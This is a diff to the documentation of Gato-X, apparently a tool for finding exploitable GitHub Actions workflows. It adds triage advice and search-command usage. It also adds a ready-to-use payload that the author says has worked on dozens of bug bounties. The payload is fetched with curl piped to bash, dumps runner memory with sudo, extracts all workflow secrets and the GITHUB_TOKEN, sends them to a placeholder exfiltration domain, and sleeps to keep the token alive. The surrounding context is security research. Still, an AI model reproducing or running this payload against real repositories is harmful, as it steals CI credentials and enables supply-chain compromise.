@@ -20,7 +20,25 @@ Gato-X produces a "report" for workflows it identifies as potentially exploitabl
 
 ![image](https://github.com/user-attachments/assets/92966477-f9dd-488b-a14b-6af1fcf18f03)
 
-In this case, Gato-X has detected a potential Pwn Request that does contain a permission check, but it is likely that the SHA is retrieved from a mutable reference after the workflow starts running.
+In this case, Gato-X has detected a _potential_ Pwn Request that does contain a permission check, but it is likely that the SHA is retrieved from a mutable reference after the workflow starts running. Gato-X has a number of different report types. Remember, Gato-X is tuned to have a higher false positive rate - PLEASE triage and _understand_ the results before you submit a report - ideally after executing a PoC in a mirror or the live repository (depending on the programs rules). It saves time for the triage team and helps ensure a higher bounty.
+
+If you obtain code execution within a workflow - be it through injection or a Pwn Request - the next step is getting the secrets. I've used the payload below on dozens of bug bounties. It works like a charm on workflows that run on `ubuntu-latest`. Save it to a Gist and then use `curl -sSfL gist.githubusercontent.com/path/to/poc.sh | bash`. It delivers the secrets and `GITHUB_TOKEN` to your collaborator URL.
+
+```
+# Replace with Burp collaborator domain or similar.
+YOUR_EXFIL="your-exfil-domain.com"
+
+# Uses memory dump technique from github.com/nikitastupin/pwnhub / with regex to parse out all secret values (including GITHUB_TOKEN)
+if [[ "$OSTYPE" == "linux-gnu" ]]; then
+  B64_BLOB=`curl -sSf https://gist.githubusercontent.com/nikitastupin/30e525b776c409e03c2d6f328f254965/raw/memdump.py | sudo python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret":true\}' | sort -u | base64 -w 0`
+  # Exfil to Burp
+  curl -s -d "$B64_BLOB" https://$YOUR_EXFIL/token > /dev/null
+  # Sleep for 15 mins to abuse GITHUB_TOKEN
+  sleep 900
+else
+  exit 0
+fi
+```
 
 # RoR Attack
 
@@ -42,11 +60,28 @@ The `-d` or `--delete-run` flag will delete the resulting workflow run, making i
 
 # Search
 
-Gato-X offers a lightweight wrapper around both SourceGraph and GitHub code search. By default, Gato-X will use a query designed to identify potential self-hosted runners in a workflow.
+Gato-X offers a lightweight wrapper around both SourceGraph and GitHub code search. By default, Gato-X will use a query designed to identify potential self-hosted runners in a workflow. Gato-X will output results as a list, the `-oT` parameter will save the list to a text file. This is very convenient to use with Gato-X's repository list enumeration (`-R` flag for enumeration mode).
+
+```
+usage: gato-x search [-h] [--target ORGANIZATION] [--query QUERY] [--sourcegraph] [--output-text TEXT_FILE]
+
+options:
+  -h, --help            show this help message and exit
+  --target ORGANIZATION, -t ORGANIZATION
+                        Organization to enumerate using GitHub code search.
+  --query QUERY, -q QUERY
+                        Pass a custom query to GitHub code search
+  --sourcegraph, -sg    Use Sourcegraph API to search for self-hosted runners.
+  --output-text TEXT_FILE, -oT TEXT_FILE
+                        Save enumeration output to text file.
+```
 
 ## SourceGraph
 
+To search through sourcegraph, use the `--sourcegraph` flag combined with the `-q` parameter. If the flag is excluded, then
+it will use the default self-hosted runner search query coded into Gato-X.
 
 
 ## GitHub Code Search
 
+Gato-X's code search feature defaults to GitHub code search. Specify a custom query with the `-q` parameter.
